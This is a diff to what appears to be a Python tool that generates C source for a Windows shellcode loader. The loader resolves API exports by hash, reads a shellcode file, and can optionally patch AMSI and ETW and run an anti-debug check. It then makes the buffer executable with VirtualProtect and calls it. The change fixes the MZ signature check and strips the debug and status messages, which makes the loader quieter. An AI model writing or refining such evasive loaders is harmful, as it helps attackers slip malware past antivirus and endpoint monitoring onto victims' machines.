@@ -89,7 +89,7 @@ static void* _resolve_export(void* module, unsigned long hash_target) {
     if (!module) return 0;
 
     unsigned char* base = (unsigned char*)module;
-    unsigned int dos_sig = *(unsigned int*)base;
+    unsigned short dos_sig = *(unsigned short*)base;
     if (dos_sig != 0x5A4D) return 0;
 
     unsigned int nt_offset = *(unsigned int*)(base + 0x3C);
@@ -108,24 +108,14 @@ static void* _resolve_export(void* module, unsigned long hash_target) {
     unsigned char* funcs_ptr = base + *(unsigned int*)(exp_dir + 0x1C);
     unsigned short* ords_ptr = (unsigned short*)(base + *(unsigned int*)(exp_dir + 0x24));
 
-    printf("[DEBUG] _resolve_export: Looking for hash 0x%08X, found %u exports\\n", hash_target, num_names);
-
     for (unsigned int i = 0; i < num_names; i++) {
         unsigned char* name_addr = base + *(unsigned int*)(names_ptr + (i * 4));
-        unsigned long h = _hash_string((const char*)name_addr);
-
-        if (i < 10) {
-            printf("[DEBUG] Export %u: %s (hash 0x%08X)\\n", i, (const char*)name_addr, h);
-        }
-
-        if (h == hash_target) {
-            printf("[DEBUG] Match found: %s\\n", (const char*)name_addr);
+        if (_hash_string((const char*)name_addr) == hash_target) {
             unsigned short ord = ords_ptr[i];
             return (void*)(base + *(unsigned int*)(funcs_ptr + (ord * 4)));
         }
     }
 
-    printf("[DEBUG] No match found for hash 0x%08X\\n", hash_target);
     return 0;
 }
 """)
@@ -244,14 +234,11 @@ int main(int argc, char* argv[]) {
 
     fclose(fp);
 
-    printf("[INFO] Loaded shellcode: %lu bytes\\n", payload_size);
 """
 
         if "amsi-bypass" in self.evasions:
             code += """
-    printf("[INFO] Applying AMSI bypass...\\n");
     if (!_patch_amsi()) {
-        printf("[ERROR] AMSI bypass failed\\n");
         free(payload);
         return 1;
     }
@@ -259,9 +246,7 @@ int main(int argc, char* argv[]) {
 
         if "etw-bypass" in self.evasions:
             code += """
-    printf("[INFO] Applying ETW bypass...\\n");
     if (!_patch_etw()) {
-        printf("[ERROR] ETW bypass failed\\n");
         free(payload);
         return 1;
     }
@@ -269,24 +254,17 @@ int main(int argc, char* argv[]) {
 
         if "anti-debug" in self.evasions:
             code += """
-    printf("[INFO] Applying anti-debug...\\n");
-    if (!_check_debug()) {
-        printf("[WARNING] Debugger detected, continuing anyway\\n");
-    }
+    _check_debug();
 """
 
         code += """
     DWORD old_protect = 0;
     if (!VirtualProtect(payload, payload_size, PAGE_EXECUTE_READWRITE, &old_protect)) {
-        printf("[ERROR] VirtualProtect failed\\n");
         free(payload);
         return 1;
     }
 
-    printf("[INFO] Executing shellcode...\\n");
     ((void (*)())payload)();
-
-    printf("[INFO] Shellcode returned\\n");
 """
 
         if "amsi-bypass" in self.evasions:
